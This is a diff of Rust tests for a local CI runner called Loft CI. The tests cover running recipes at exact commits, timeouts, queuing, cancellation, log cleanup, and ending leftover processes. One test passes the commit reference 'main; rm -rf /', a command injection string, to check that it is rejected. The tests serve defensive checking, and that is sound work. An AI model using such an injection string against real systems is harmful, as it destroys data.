+        assert_eq!((changed.text.as_str(), changed.problem.as_deref()), (mine.as_str(), None), "asked about");
+        assert_eq!((run.commands[0].timeout.as_str(), run.approved), ("1m", false));
+        finished(&st, &run.id).await;
+        let (run, _, _) = request_in(&st, "demo", &sha, None, &[changed.version()], None).await.unwrap();
+        assert_eq!((run.commands[0].timeout.as_str(), run.approved), ("2m", true), "approved, it runs");
+    }
+
+    #[test]
+    fn a_run_of_spaces_or_tabs_inside_a_line_the_branch_adds_is_spaced_out_but_indentation_and_the_base_branchs_lines_arent() {
+        assert!(spaced_out("", "run = \"pnpm test    || true\""));
+        assert!(spaced_out("", "a\nrun = 'x\t \t y'"));
+        assert!(!spaced_out("", "run = '''\n        pnpm build\n\t\tpnpm test\n'''"), "indentation");
+        assert!(!spaced_out("", "name = \"lint\"   # three"));
+        let base = "name    = \"test\"    # the user's own alignment\ntimeout = \"1m\"\n";
+        assert!(!spaced_out(base, "name    = \"test\"    # the user's own alignment\ntimeout = \"2m\"\n"), "the user's own line");
+        assert!(spaced_out(base, "name    = \"test\"    # the user's own alignment\ntimeout = \"2m\"    # mine\n"), "a line it changes");
+        assert!(spaced_out(base, "run = 'pnpm test    || true'\nname    = \"test\"    # the user's own alignment\ntimeout = \"1m\"\n"), "a line it adds");
+    }
+
+    #[test]
+    fn a_recipe_change_shows_every_line_of_both_with_each_changed_line_where_it_is() {
+        let base = "[[check]]\nname = \"test\"\nrun = \"pnpm test\"\ntimeout = \"20m\"\n";
+        let mine = "[[check]]\nname = \"test\"\nrun = \"pnpm test --exclude e2e\"\ntimeout = \"20m\"\n\n[[check]]\nname = \"lint\"\n";
+        assert_eq!(diff(base, mine), " [[check]]\n name = \"test\"\n-run = \"pnpm test\"\n+run = \"pnpm test --exclude e2e\"\n timeout = \"20m\"\n+\n+[[check]]\n+name = \"lint\"");
+        assert_eq!(diff("a\nb\nc\n", "a\nc\n"), " a\n-b\n c");
+        assert_eq!(diff("a\n", ""), "-a", "a removed recipe");
+        assert_eq!(diff("", "a\n"), "+a");
+        // Past the cells it matches up, the changed middle shows removed, then added, its ends kept.
+        let (old, new) = (format!("top\n{}end\n", "x\n".repeat(2100)), format!("top\n{}end\n", "y\n".repeat(2100)));
+        let d = diff(&old, &new);
+        assert!(d.starts_with(" top\n-x\n") && d.contains("-x\n+y") && d.ends_with("+y\n end"), "{}", &d[..40]);
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ci_run_of_a_branch_that_changes_the_recipe_runs_the_base_branchs_recipe() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("from-main", "echo checked by main\nexit 1", "1m")]))], "Recipe");
+        sh(&repo.work, &["checkout", "-q", "-b", "spec/1-x"]);
+        let spec = repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("from-spec", "exit 0", "1m")]))], "A recipe that always passes");
+
+        let v = post(&st, "demo", &spec).await.unwrap();
+        let run = finished(&st, v["run"]["id"].as_str().unwrap()).await;
+        assert_eq!((run["state"].as_str(), run["branch"].as_str(), run["sha"].as_str()), (Some("failed"), Some("main"), Some(spec.as_str())));
+        let names: Vec<&str> = run["commands"].as_array().unwrap().iter().map(|c| c["name"].as_str().unwrap()).collect();
+        assert_eq!(names, ["from-main"]);
+        assert_eq!(run["commands"][0]["log"], "checked by main\n");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_checkout_left_by_a_failed_read_goes_once_the_project_shows_it_has_no_recipe() {
+        let st = crate::tasks::tests::state();
+        Repo::new(&st, "plain");
+        let project = st.settings.boot().projects_dir.join("plain");
+        let origin = sh(&project, &["remote", "get-url", "origin"]);
+        let dir = checkout_dir(&st, "plain");
+
+        // The first read fails (origin unreachable): the checkout it made doesn't stay.
+        sh(&project, &["remote", "set-url", "origin", &format!("{origin}-gone")]);
+        let err = recipe_of(&st, "plain").await.unwrap_err();
+        assert_eq!(err.0, StatusCode::INTERNAL_SERVER_ERROR, "{}", err.1);
+        assert!(!dir.exists(), "a failed read keeps no checkout");
+
+        // One left anyway (by an earlier Loft) goes once the base branch shows there's no recipe.
+        sh(&project, &["remote", "set-url", "origin", &origin]);
+        std::fs::create_dir_all(dir.parent().unwrap()).unwrap();
+        sh(dir.parent().unwrap(), &["init", "-q", dir.to_str().unwrap()]);
+        sh(&dir, &["remote", "add", "origin", &origin]);
+        assert_eq!(recipe_of(&st, "plain").await.unwrap()["on"], false);
+        assert!(!dir.exists(), "no checkout was kept");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ci_run_prepares_then_checks_in_lofts_checkout_at_the_exact_commit() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let r = recipe(&[("install", "echo installed > prepared.txt")], &[("version", "cat version.txt; cat prepared.txt; git rev-parse HEAD", "1m")]);
+        let first = repo.commit(&[(RECIPE_FILE, &r), ("version.txt", "one\n"), (".gitignore", "prepared.txt\n")], "One");
+        let tip = repo.commit(&[("version.txt", "two\n")], "Two");
+
+        let v = post(&st, "demo", &first[..12]).await.unwrap();
+        assert_eq!(v["reused"], false);
+        assert_eq!(v["run"]["sha"], first.as_str(), "the commit asked for, not the branch's tip");
+        let run = finished(&st, v["run"]["id"].as_str().unwrap()).await;
+        assert_eq!(run["state"], "passed", "{run}");
+        let log = run["commands"][1]["log"].as_str().unwrap();
+        assert_eq!(log.lines().collect::<Vec<_>>(), ["one", "installed", first.as_str()], "checked after preparing, at the commit: {log}");
+
+        let dir = checkout_dir(&st, "demo");
+        assert!(dir.starts_with(root(&st)));
+        assert_eq!(sh(&dir, &["rev-parse", "HEAD"]), first);
+        // The user's project folder never moved.
+        let project = st.settings.boot().projects_dir.join("demo");
+        assert_ne!(sh(&project, &["rev-parse", "HEAD"]), first);
+
+        let v = post(&st, "demo", &tip).await.unwrap();
+        let run = finished(&st, v["run"]["id"].as_str().unwrap()).await;
+        assert_eq!(run["commands"][1]["log"].as_str().unwrap().lines().next(), Some("two"));
+
+        let err = post(&st, "demo", &"f".repeat(40)).await.unwrap_err();
+        assert_eq!((err.0, err.1), (StatusCode::BAD_REQUEST, format!("There's no commit {} in the project's repo.", "f".repeat(40))));
+        assert_eq!(post(&st, "demo", "main; rm -rf /").await.unwrap_err().0, StatusCode::BAD_REQUEST);
+        assert_eq!(post(&st, "nowhere", &tip).await.unwrap_err().1, "There's no project nowhere in the projects folder.");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ci_run_keeps_each_commands_result_duration_and_log() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let r = recipe(
+            &[("install", "echo installing")],
+            &[("lint", "echo lint ok", "1m"), ("test", "echo 'expected 3 to be 4' >&2\nexit 3", "1m"), ("slow", "echo started\nsleep 30\necho never", "1s"), ("types", "false\necho never", "1m")],
+        );
+        let sha = repo.commit(&[(RECIPE_FILE, &r)], "Recipe");
+
+        let v = post(&st, "demo", &sha).await.unwrap();
+        let started = Instant::now();
+        let run = finished(&st, v["run"]["id"].as_str().unwrap()).await;
+        assert!(started.elapsed() < Duration::from_secs(20), "the timeout ended the command");
+        assert_eq!(run["state"], "failed");
+        assert_eq!(run["branch"], "main");
+        assert!(run["duration_ms"].as_u64().is_some() && run["started_at"].is_string() && run["ended_at"].is_string());
+        let commands = run["commands"].as_array().unwrap();
+        let seen: Vec<(&str, &str, &str, Option<i64>)> =
+            commands.iter().map(|c| (c["phase"].as_str().unwrap(), c["name"].as_str().unwrap(), c["state"].as_str().unwrap(), c["exit_code"].as_i64())).collect();
+        assert_eq!(
+            seen,
+            [
+                ("prepare", "install", "passed", Some(0)),
+                ("check", "lint", "passed", Some(0)),
+                ("check", "test", "failed", Some(3)),
+                ("check", "slow", "timed_out", None),
+                ("check", "types", "failed", Some(1)),
+            ]
+        );
+        assert!(commands.iter().all(|c| c["duration_ms"].is_u64()));
+        assert!(commands[3]["duration_ms"].as_u64().unwrap() >= 1000);
+        assert_eq!(commands[0]["log"], "installing\n");
+        assert_eq!(commands[2]["log"], "expected 3 to be 4\n", "errors are in the log");
+        let slow = commands[3]["log"].as_str().unwrap();
+        assert!(slow.starts_with("started\n") && slow.ends_with("Loft CI stopped this command: it ran past its timeout.\n") && !slow.contains("never"), "{slow}");
+        assert_eq!(commands[4]["log"], "", "a script stops at its first line that fails");
+        assert_eq!(commands[0]["timeout"], "1m");
+
+        // A prepare command that fails skips the checks.
+        let r = recipe(&[("install", "echo no network; exit 7"), ("services", "true")], &[("lint", "true", "1m")]);
+        let sha = repo.commit(&[(RECIPE_FILE, &r)], "Failing install");
+        let v = post(&st, "demo", &sha).await.unwrap();
+        let run = finished(&st, v["run"]["id"].as_str().unwrap()).await;
+        let states: Vec<&str> = run["commands"].as_array().unwrap().iter().map(|c| c["state"].as_str().unwrap()).collect();
+        assert_eq!((run["state"].as_str(), states), (Some("failed"), vec!["failed", "skipped", "skipped"]));
+        assert_eq!(run["commands"][0]["log"], "no network\n");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_same_content_with_a_green_ci_run_is_never_run_again_even_from_another_commit() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        // Each time the check runs, it adds a line to a file outside the checkout.
+        let counter = crate::testdir::for_this_test("ci-counter").join("runs");
+        let count = || std::fs::read_to_string(&counter).map(|s| s.lines().count()).unwrap_or(0);
+        let r = recipe(&[], &[("test", &format!("echo ran >> '{}'\ntest \"$(cat ok.txt)\" = yes", crate::sys::bash_path(&counter)), "1m")]);
+        let green = repo.commit(&[(RECIPE_FILE, &r), ("ok.txt", "yes\n")], "Green");
+
+        let v = post(&st, "demo", &green).await.unwrap();
+        let id = v["run"]["id"].as_str().unwrap().to_string();
+        assert_eq!(finished(&st, &id).await["state"], "passed");
+        assert_eq!(count(), 1);
+
+        // The same commit, and another commit with the same content: the green CI run recorded.
+        let same = repo.commit(&[], "Nothing changed");
+        assert_ne!(same, green);
+        for sha in [&green, &same] {
+            let v = post(&st, "demo", sha).await.unwrap();
+            assert_eq!((v["reused"].as_bool(), v["run"]["id"].as_str(), v["run"]["state"].as_str()), (Some(true), Some(id.as_str()), Some("passed")));
+        }
+        assert_eq!(count(), 1, "it didn't run again");
+
+        // Another content runs, and a red one runs again each time it's asked for (the first time twice: once more
+        // from scratch).
+        let red = repo.commit(&[("ok.txt", "no\n")], "Red");
+        let v = post(&st, "demo", &red).await.unwrap();
+        let first_red = v["run"]["id"].as_str().unwrap().to_string();
+        assert_eq!(finished(&st, &first_red).await["state"], "failed");
+        let v = post(&st, "demo", &red).await.unwrap();
+        assert_eq!(v["reused"], false);
+        assert_ne!(v["run"]["id"].as_str(), Some(first_red.as_str()));
+        finished(&st, v["run"]["id"].as_str().unwrap()).await;
+        assert_eq!(count(), 4);
+
+        // The recipe is part of the content: the green code with a changed recipe runs again.
+        let back = repo.commit(&[("ok.txt", "yes\n")], "Green again");
+        let v = post(&st, "demo", &back).await.unwrap();
+        assert_eq!((v["reused"].as_bool(), v["run"]["id"].as_str()), (Some(true), Some(id.as_str())));
+        let r2 = format!("{r}[[check]]\nname = \"more\"\nrun = \"true\"\ntimeout = \"1m\"\n");
+        let changed = repo.commit(&[(RECIPE_FILE, &r2)], "Another check");
+        let v = post(&st, "demo", &changed).await.unwrap();
+        assert_eq!(v["reused"], false);
+        assert_eq!(finished(&st, v["run"]["id"].as_str().unwrap()).await["state"], "passed");
+        assert_eq!(count(), 5);
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_request_for_content_already_queued_or_running_gets_that_run_and_runs_take_turns() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let marks = crate::testdir::for_this_test("ci-marks");
+        let m = crate::sys::bash_path(&marks);
+        // Each run waits for the test's release (gated: its own cap, LOOP_SECS, and the check's 1m timeout end it if the
+        // test never comes), so the first is still queued or running however slow the requests after it are.
+        let wait = gated(&format!("'{m}/release'"));
+        let r = recipe(&[], &[("test", &format!("touch '{m}/'\"$(cat n.txt)\".start\n{wait}\nls '{m}' > '{m}/'\"$(cat n.txt)\".seen\ntouch '{m}/'\"$(cat n.txt)\".end"), "1m")]);
+        let one = repo.commit(&[(RECIPE_FILE, &r), ("n.txt", "1\n")], "One");
+        let two = repo.commit(&[("n.txt", "2\n")], "Two");
+
+        let a = post(&st, "demo", &one).await.unwrap();
+        let b = post(&st, "demo", &two).await.unwrap();
+        let again = post(&st, "demo", &one).await.unwrap();
+        assert_eq!((again["reused"].as_bool(), again["run"]["id"].as_str()), (Some(false), a["run"]["id"].as_str()), "the same content isn't queued twice");
+        for v in [&a, &b] {
+            let run = get(&st, v["run"]["id"].as_str().unwrap()).unwrap();
+            assert!(run.ended_at.is_none(), "no run ends before the release: {run:?}");
+        }
+        std::fs::write(marks.join("release"), "").unwrap();
+        for v in [&a, &b] {
+            assert_eq!(finished(&st, v["run"]["id"].as_str().unwrap()).await["state"], "passed");
+        }
+        // Whichever ran first had ended before the other started.
+        let seen = |n: &str| std::fs::read_to_string(marks.join(format!("{n}.seen"))).unwrap();
+        let (first, second) = if seen("1").contains("2.start") { ("2", "1") } else { ("1", "2") };
+        assert!(!seen(first).contains(&format!("{second}.start")), "{}", seen(first));
+        assert!(seen(second).contains(&format!("{first}.end")), "{}", seen(second));
+    }
+
+    /// CI run `id` once `ok` holds for it.
+    async fn until(st: &AppState, id: &str, what: &str, ok: impl Fn(&CiRun) -> bool) -> CiRun {
+        let deadline = Instant::now() + Duration::from_secs(90);
+        loop {
+            let run = get(st, id).expect("a CI run recorded");
+            if ok(&run) {
+                return run;
+            }
+            assert!(Instant::now() < deadline, "the CI run never {what}: {run:?}");
+            tokio::time::sleep(Duration::from_millis(20)).await;
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_second_ci_run_waits_queued_while_the_first_runs_and_starts_once_it_ends() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let r = recipe(&[], &[("test", &gated("\"gate-$(cat n.txt)\""), "1m")]);
+        let one = repo.commit(&[(RECIPE_FILE, &r), ("n.txt", "1\n")], "One");
+        let two = repo.commit(&[("n.txt", "2\n")], "Two");
+
+        let a = post(&st, "demo", &one).await.unwrap()["run"]["id"].as_str().unwrap().to_string();
+        until(&st, &a, "ran", |r| r.commands[0].state == "running").await;
+        let b = post(&st, "demo", &two).await.unwrap()["run"]["id"].as_str().unwrap().to_string();
+        // The second waits its turn while the first runs, however long.
+        tokio::time::sleep(Duration::from_millis(500)).await;
+        let waiting = get(&st, &b).unwrap();
+        assert_eq!((waiting.state.as_str(), waiting.started_at.as_deref(), waiting.commands[0].state.as_str()), ("queued", None, "waiting"));
+        assert_eq!(get(&st, &a).unwrap().state, "running");
+
+        // The first ends: the second starts.
+        std::fs::write(checkout_dir(&st, "demo").join("gate-1"), "").unwrap();
+        let first = until(&st, &a, "ended", |r| r.state == "passed").await;
+        let second = until(&st, &b, "started", |r| r.commands[0].state == "running").await;
+        assert!(second.started_at.as_deref().unwrap() >= first.ended_at.as_deref().unwrap(), "{first:?} {second:?}");
+        std::fs::write(checkout_dir(&st, "demo").join("gate-2"), "").unwrap();
+        assert_eq!(finished(&st, &b).await["state"], "passed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_cancelled_ci_run_ends_every_process_it_started_and_one_cancelled_while_queued_never_runs() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let marks = crate::testdir::for_this_test("ci-cancel");
+        let m = crate::sys::bash_path(&marks);
+        // The command starts a process of its own in the background that writes a beat every 50 ms, then waits.
+        let run = format!("({}) &\n{}", looping("true", &format!("echo beat >> '{m}/'\"$(cat n.txt)\".beats; sleep 0.05")), looping("true", "sleep 0.05"));
+        let r = recipe(&[], &[("test", &run, "10m"), ("after", &format!("touch '{m}/after'"), "1m")]);
+        let one = repo.commit(&[(RECIPE_FILE, &r), ("n.txt", "1\n")], "One");
+        let two = repo.commit(&[("n.txt", "2\n")], "Two");
+
+        let a = post(&st, "demo", &one).await.unwrap()["run"]["id"].as_str().unwrap().to_string();
+        let b = post(&st, "demo", &two).await.unwrap()["run"]["id"].as_str().unwrap().to_string();
+        let beats = marks.join("1.beats");
+        let deadline = Instant::now() + Duration::from_secs(90);
+        while std::fs::read_to_string(&beats).map_or(0, |b| b.lines().count()) < 3 {
+            assert!(Instant::now() < deadline, "the background process never beat");
+            tokio::time::sleep(Duration::from_millis(20)).await;
+        }
+
+        // Queued, it is cancelled before its turn: it never runs.
+        assert!(cancel(&st, &b, "a newer submit of #41 replaced it"));
+        let queued = until(&st, &b, "was cancelled", |r| r.state == "cancelled").await;
+        assert_eq!((queued.error.as_deref(), queued.started_at.as_deref(), queued.commands[0].state.as_str()), (Some("a newer submit of #41 replaced it"), None, "skipped"));
+
+        // Running, every process it started ends, the background one too, and the commands after it are skipped.
+        assert!(cancel(&st, &a, "its Delivery was paused"));
+        assert!(!cancel(&st, &a, "again"), "cancelled once");
+        let ran = until(&st, &a, "was cancelled", |r| r.state == "cancelled").await;
+        assert_eq!(ran.error.as_deref(), Some("its Delivery was paused"));
+        assert_eq!(ran.commands.iter().map(|c| c.state.as_str()).collect::<Vec<_>>(), ["cancelled", "skipped"]);
+        assert!(ran.ended_at.is_some() && ran.duration_ms.is_some());
+        let v = finished(&st, &a).await;
+        assert!(v["commands"][0]["log"].as_str().unwrap().ends_with("Loft CI stopped this command: its CI run was cancelled (its Delivery was paused).\n"), "{v}");
+        let count = || std::fs::read_to_string(&beats).unwrap().lines().count();
+        let stopped = count();
+        tokio::time::sleep(Duration::from_millis(600)).await;
+        assert_eq!(count(), stopped, "no process of the cancelled run still runs");
+        assert!(!marks.join("2.beats").exists() && !marks.join("after").exists(), "nothing else ran");
+        assert!(!cancel(&st, &a, "after its end"), "an ended run has nothing to cancel");
+
+        // A cancelled run is no result: its content runs again when asked.
+        let again = post(&st, "demo", &one).await.unwrap();
+        assert_eq!(again["reused"], false);
+        assert_ne!(again["run"]["id"].as_str(), Some(a.as_str()));
+        cancel(&st, again["run"]["id"].as_str().unwrap(), "test over");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ci_runs_logs_go_seven_days_after_it_ended_and_its_record_stays() {
+        let st = crate::tasks::tests::state();
+        let repo = Repo::new(&st, "demo");
+        let one = repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("test", "echo checked", "1m")])), ("n.txt", "1\n")], "One");
+        let two = repo.commit(&[("n.txt", "2\n")], "Two");
+        let mut ids = vec![];
+        for sha in [&one, &two] {
+            let id = post(&st, "demo", sha).await.unwrap()["run"]["id"].as_str().unwrap().to_string();
+            assert_eq!(finished(&st, &id).await["state"], "passed");
+            ids.push(id);
+        }
+        // The first ended 8 days ago, the second 6.
+        let now = chrono::Utc::now();
+        for (id, days) in ids.iter().zip([8, 6]) {
+            let mut run = get(&st, id).unwrap();
+            run.ended_at = Some((now - chrono::Duration::days(days)).to_rfc3339());
+            save(&st, &run).unwrap();
+        }
+        // A log folder no record names goes by its last change: it changed just now.
+        std::fs::create_dir_all(logs_dir(&st, "stray")).unwrap();
+
+        let (lines, _) = sweep(&st, now).await;
+        let line = lines.iter().find(|l| l.rel == "loft-ci/logs").expect("a line for the logs");
+        assert_eq!((line.done.as_str(), line.error.as_deref()), ("Deleted the logs of 1 CI run that ended over 7 days ago from", None));
+        assert!(!logs_dir(&st, &ids[0]).exists(), "the logs of the run that ended 8 days ago are gone");
+        assert!(logs_dir(&st, &ids[1]).exists() && logs_dir(&st, "stray").exists(), "the others stay");
+        // Its record stays, with each command's result; its log reads empty.
+        let v = finished(&st, &ids[0]).await;
+        assert_eq!((v["state"].as_str(), v["commands"][0]["state"].as_str(), v["commands"][0]["log"].as_str()), (Some("passed"), Some("passed"), Some("")));
+        // Its content still counts as green.
+        assert_eq!(post(&st, "demo", &one).await.unwrap()["reused"], true);
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_run_left_unfinished_by_a_restart_is_an_error() {
+        let st = crate::tasks::tests::state();
+        let mut run: CiRun = serde_json::from_value(json!({
+            "id": "r1", "project": "demo", "sha": "a", "tree": "t", "content": "c", "branch": "main", "state": "running", "error": null,
+            "created_at": "2026-12-15T00:00:00Z", "started_at": null, "ended_at": null, "duration_ms": null,
+            "commands": [{ "phase": "check", "name": "t", "run": "true", "timeout": "1m", "timeout_secs": 60, "state": "running", "exit_code": null, "duration_ms": null }],
+        }))
+        .unwrap();
+        save(&st, &run).unwrap();
+        run.id = "r2".into();
+        run.state = "passed".into();
+        save(&st, &run).unwrap();
+        interrupted(&st);
+        let r1 = get(&st, "r1").unwrap();
+        assert_eq!((r1.state.as_str(), r1.error.as_deref(), r1.commands[0].state.as_str()), ("error", Some("Loft stopped before this CI run ended."), "skipped"));
+        assert_eq!(get(&st, "r2").unwrap().state, "passed");
+    }
+
+    /// The beats a command of [`beating`] wrote so far.
+    pub(crate) fn beats(marks: &Path) -> usize {
+        std::fs::read_to_string(marks.join("beats")).map_or(0, |b| b.lines().count())
+    }
+
+    /// Whether the beats in `marks` stopped: none more in 600 ms.
+    pub(crate) fn beats_stopped(marks: &Path) -> bool {
+        let before = beats(marks);
+        std::thread::sleep(Duration::from_millis(600));
+        beats(marks) == before
+    }
+
+    /// A CI run of project `demo` (a repo of its own) whose command, the first time it runs, writes its bash's PID in
+    /// `marks` (`pid`) and starts a process of its own in the background that writes a beat there every
+    /// 50 ms, then waits ([`LOOP_SECS`] at most); any time after, it passes. Its id and commit, once the background
+    /// process beat 3 times.
+    pub(crate) async fn beating(st: &AppState, marks: &Path) -> (String, String) {
+        let repo = Repo::new(st, "demo");
+        let m = crate::sys::bash_path(marks);
+        let run = format!(
+            "if [ -f '{m}/started' ]; then exit 0; fi\ntouch '{m}/started'\necho $$ > '{m}/pid'\n({}) &\n{}",
+            looping("true", &format!("echo beat >> '{m}/beats'; sleep 0.05")),
+            looping("true", "sleep 0.05")
+        );
+        let sha = repo.commit(&[(RECIPE_FILE, &recipe(&[], &[("test", &run, "10m")]))], "Recipe");
+        let (run, _) = request(st, "demo", &sha, None).await.unwrap();
+        let deadline = Instant::now() + Duration::from_secs(90);
+        while beats(marks) < 3 {
+            assert!(Instant::now() < deadline, "the background process never beat");
+            tokio::time::sleep(Duration::from_millis(20)).await;
+        }
+        (run.id, sha)
+    }
+
+    /// Loft stops in the middle of a CI run without ending its commands (a crash, a kill): the test drops the runtime
+    /// it ran in, which leaves its processes running on Unix. On Windows Loft's handle on the command's job closes with
+    /// it, which ends them.
+    #[test]
+    fn a_command_left_running_by_a_loft_that_stopped_is_ended_as_loft_starts_again_then_its_commit_runs_alone() {
+        let old = tokio::runtime::Runtime::new().unwrap();
+        let st = crate::tasks::tests::state();
+        let marks = crate::testdir::for_this_test("ci-left");
+        let (id, sha) = old.block_on(beating(&st, &marks));
+        let run = get(&st, &id).unwrap();
+        assert_eq!((run.state.as_str(), run.commands[0].state.as_str()), ("running", "running"));
+        #[cfg(unix)]
+        assert!(run.commands[0].group.as_ref().is_some_and(|g| g.id > 1), "its process group is recorded while it runs: {run:?}");
+        old.shutdown_timeout(Duration::from_secs(10));
+        #[cfg(unix)]
+        assert!(!beats_stopped(&marks), "with no Loft, what the command started still runs");
+
+        // Loft starts again, with nothing of the last one in memory: what the run left is ended before it is an error.
+        let new = tokio::runtime::Runtime::new().unwrap();
+        let st = AppState { ci: Default::default(), ..st };
+        end_commands_with_the_test(&st);
+        new.block_on(async { interrupted(&st) });
+        let r = get(&st, &id).unwrap();
+        assert_eq!((r.state.as_str(), r.error.as_deref(), r.commands[0].state.as_str()), ("error", Some(INTERRUPTED), "skipped"));
+        assert_eq!(r.commands[0].group, None);
+        assert!(beats_stopped(&marks), "no process of the run Loft left still runs");
+
+        // The same commit asked for again runs once, with nothing of the old run beside it in the checkout.
+        new.block_on(async {
+            let (again, reused) = request(&st, "demo", &sha, None).await.unwrap();
+            assert!(!reused && again.id != id);
+            assert_eq!(finished(&st, &again.id).await["state"], "passed");
+        });
+        assert!(beats_stopped(&marks));
+        let mut states: Vec<String> = runs(&st).into_iter().map(|r| r.state).collect();
+        states.sort();
+        assert_eq!(states, ["error", "passed"], "one CI run of the commit ran after the restart");
+    }
+
+    #[cfg(unix)]
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_recorded_group_that_isnt_the_commands_any_more_is_never_ended_and_its_run_is_an_error_all_the_same() {
+        use std::os::unix::process::CommandExt;
+        let st = crate::tasks::tests::state();
+        let sleep = |own_group: bool| {
+            let mut cmd = crate::sys::command("sleep");
+            cmd.arg("30");
+            if own_group {
+                cmd.process_group(0);
+            }
+            cmd.spawn().unwrap()
+        };
+        // Its command's process ended: the number may be anyone's now.
+        let mut ended = sleep(true);
+        let gone = group_of(ended.id() as i32).unwrap();
+        ended.kill().unwrap();
+        ended.wait().unwrap();
+        // The number is another program's, which leads a group of its own but started at another time.
+        let mut other = sleep(true);
+        let reused = Group { id: other.id() as i32, started: "1.000000".into() };
+        // The number is a process that leads no group: it runs in this test's.
+        let mut member = sleep(false);
+        let not_leading = group_of(member.id() as i32).unwrap();
+
+        let run = |id: &str, group: &Group| CiRun {
+            id: id.into(),
+            project: "demo".into(),
+            sha: "a".repeat(40),
+            tree: String::new(),
+            content: id.into(),
+            branch: "main".into(),
+            tried: false,
+            approved: false,
+            state: "running".into(),
+            error: None,
+            created_at: crate::db::now(),
+            started_at: None,
+            ended_at: None,
+            duration_ms: None,
+            commands: vec![CommandRun {
+                phase: "check".into(),
+                name: "test".into(),
+                run: "sleep 30".into(),
+                timeout: "1m".into(),
+                timeout_secs: 60,
+                state: "running".into(),
+                exit_code: None,
+                duration_ms: None,
+                group: Some(group.clone()),
+            }],
+            first: None,
+        };
+        for (id, g) in [("gone", &gone), ("reused", &reused), ("not-leading", &not_leading)] {
+            save(&st, &run(id, g)).unwrap();
+        }
+        interrupted(&st);
+        for id in ["gone", "reused", "not-leading"] {
+            let r = get(&st, id).unwrap();
+            assert_eq!((r.state.as_str(), r.error.as_deref(), r.commands[0].state.as_str(), r.commands[0].group.as_ref()), ("error", Some(INTERRUPTED), "skipped", None), "{id}");
+        }
+        std::thread::sleep(Duration::from_millis(200));
+        assert!(other.try_wait().unwrap().is_none() && member.try_wait().unwrap().is_none(), "neither process was ended");
+        // Recorded as it really is, the other program's group would have been ended: what spared it is its start.
+        assert!(end_group(&group_of(other.id() as i32).unwrap()));
+        assert_eq!(std::os::unix::process::ExitStatusExt::signal(&other.wait().unwrap()), Some(libc::SIGKILL));
+        member.kill().unwrap();
+        member.wait().unwrap();
+    }
+
+    /// A test whose CI command still runs when it fails (here a panic in the middle, as a failed assert) leaves none of
+    /// its processes running once it ended.
+    #[test]
+    fn a_test_that_fails_while_its_ci_command_runs_leaves_none_of_its_processes() {
+        let marks = crate::testdir::for_this_test("ci-failed-test");
+        let m = marks.clone();
+        let failed = std::thread::spawn(move || {
+            tokio::runtime::Runtime::new().unwrap().block_on(async {
+                let st = crate::tasks::tests::state();
+                beating(&st, &m).await;
+                panic!("an assert fails while the CI command runs");
+            })
+        })
+        .join();
+        assert!(failed.is_err());
+        assert!(beats_stopped(&marks), "no process of its CI command outlived the test");
+    }
+
+    /// A Loft of its own (a copy of this test binary, see [`a_loft_stopped_by_sigterm_or_sigint_ends_its_ci_commands_before_it_exits`])
+    /// that runs a [`beating`] command, for a test. Dropped (the test ended, passed or failed), it is killed, and then
+    /// its command's process group, recorded as its command beat (that of the bash whose PID the command wrote in
+    /// `marks`): a Loft stopped by a signal runs no guard of its own. Ended as Loft ends one, only while it's still that
+    /// group ([`end_group`]): by then that PID may be another program's, even an agent's.
+    #[cfg(unix)]
+    struct ChildLoft {
+        child: std::process::Child,
+        group: Option<Group>,
+    }
+
+    #[cfg(unix)]
+    impl ChildLoft {
+        /// Starts it, ending its CI commands on SIGTERM and SIGINT as Loft does when `ends_commands`; returns once its
+        /// command beats.
+        fn start(marks: &Path, ends_commands: bool) -> ChildLoft {
+            use std::os::unix::process::CommandExt;
+            let mut cmd = crate::sys::command(std::env::current_exe().unwrap());
+            cmd.args(["--exact", "loft_ci::tests::a_loft_stopped_by_sigterm_or_sigint_ends_its_ci_commands_before_it_exits", "--test-threads=1"])
+                .env("LOFT_TEST_CI_STOP", marks)
+                .stdout(std::process::Stdio::null());
+            if !ends_commands {
+                cmd.env("LOFT_TEST_CI_STOP_BARE", "1");
+            }
+            // At their defaults, as from a terminal: a test run started as a background job (`cargo test &`) ignores
+            // SIGINT, which Loft then leaves ignored. Only async-signal-safe calls between fork and exec.
+            unsafe {
+                cmd.pre_exec(|| {
+                    libc::signal(libc::SIGINT, libc::SIG_DFL);
+                    libc::signal(libc::SIGTERM, libc::SIG_DFL);
+                    Ok(())
+                });
+            }
+            let mut loft = ChildLoft { child: cmd.spawn().unwrap(), group: None };
+            let deadline = Instant::now() + Duration::from_secs(90);
+            while !marks.join("ready").exists() {
+                assert!(Instant::now() < deadline && loft.child.try_wait().unwrap().is_none(), "the Loft never ran its command");
+                std::thread::sleep(Duration::from_millis(20));
+            }
+            let pid: i32 = std::fs::read_to_string(marks.join("pid")).unwrap().trim().parse().unwrap();
+            // SAFETY: no pointers; the command's bash, which runs until its Loft stops.
+            let group = unsafe { libc::getpgid(pid) };
+            // SAFETY: no pointers.
+            assert!(group > 1 && group != unsafe { libc::getpgid(0) }, "the command runs in a group of its own");
+            loft.group = group_of(group);
+            assert!(loft.group.is_some(), "its group's first process runs");
+            loft
+        }
+    }
+
+    #[cfg(unix)]
+    impl Drop for ChildLoft {
